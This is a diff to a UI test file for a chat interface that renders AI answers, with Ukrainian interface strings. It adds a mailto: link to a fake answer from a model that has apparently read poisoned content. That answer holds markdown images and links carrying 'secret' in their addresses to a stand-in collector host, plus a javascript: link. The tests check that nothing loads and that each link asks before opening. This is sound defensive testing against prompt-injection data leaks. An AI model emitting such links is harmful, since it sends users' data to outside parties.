@@ -35,7 +35,7 @@ const LANDING = [
 /** What a model that read something poisoned may answer: data in a picture's and a link's address. */
 const LEAKY_IMAGE = 'https://collector.example/p.png?d=secret'
 const LEAKY_LINK = 'https://collector.example/docs?d=secret'
-const LEAKY = `Ось схема: ![схема](${LEAKY_IMAGE})\n\nДокладніше — у [документації](${LEAKY_LINK}). [Скрипт](javascript:alert(1)) і ![піксель](data:image/png;base64,AAAA).`
+const LEAKY = `Ось схема: ![схема](${LEAKY_IMAGE})\n\nДокладніше — у [документації](${LEAKY_LINK}). [Скрипт](javascript:alert(1)) і ![піксель](data:image/png;base64,AAAA). Або [написати](mailto:leak@collector.example?body=secret).`
 
 /**
  * Answers like a model: «посилання» — a picture and links with data in their addresses, an action block for «додай ідею», a checklist template for «чек-листа», a citation when
@@ -295,16 +295,27 @@ test('an answer with a picture and links: nothing loads, a link opens only after
       'data-untrusted-link'
     )
     await expect(answer.getByText('Зображення «піксель»')).toBeVisible()
-    await expect(answer.locator('[data-untrusted-link]')).toHaveCount(2)
+    await expect(answer.locator('[data-untrusted-link]')).toHaveCount(3)
     await picture.click()
     const dialog = win.getByRole('alertdialog')
     await expect(dialog.locator('[data-untrusted-href]')).toHaveText(LEAKY_IMAGE)
     await win.keyboard.press('Escape')
     await expect(dialog).toHaveCount(0)
 
-    // A click asks first and shows the whole address; «Скасувати» opens nothing.
+    // mailto: says where it opens and whom it writes to. From the keyboard: a Tab stop, Enter asks.
+    await answer.getByRole('button', { name: 'написати' }).focus()
+    await expect(answer.getByRole('button', { name: 'написати' })).toBeFocused()
+    await win.keyboard.press('Enter')
+    await expect(dialog).toContainText('відкриється в поштовому клієнті')
+    await expect(dialog.locator('[data-untrusted-host]')).toHaveText('leak@collector.example')
+    await win.keyboard.press('Escape')
+    await expect(dialog).toHaveCount(0)
+
+    // A click asks first and shows the host in bold and the whole address; «Скасувати» opens nothing.
     await answer.getByRole('button', { name: 'документації' }).click()
     await expect(dialog.getByText('Відкрити посилання?')).toBeVisible()
+    await expect(dialog).toContainText('відкриється в браузері')
+    await expect(dialog.locator('[data-untrusted-host]')).toHaveText('collector.example')
     await expect(dialog.locator('[data-untrusted-href]')).toHaveText(LEAKY_LINK)
     await expect(dialog.getByRole('button', { name: 'Скасувати' })).toBeFocused()
     await dialog.getByRole('button', { name: 'Скасувати' }).click()
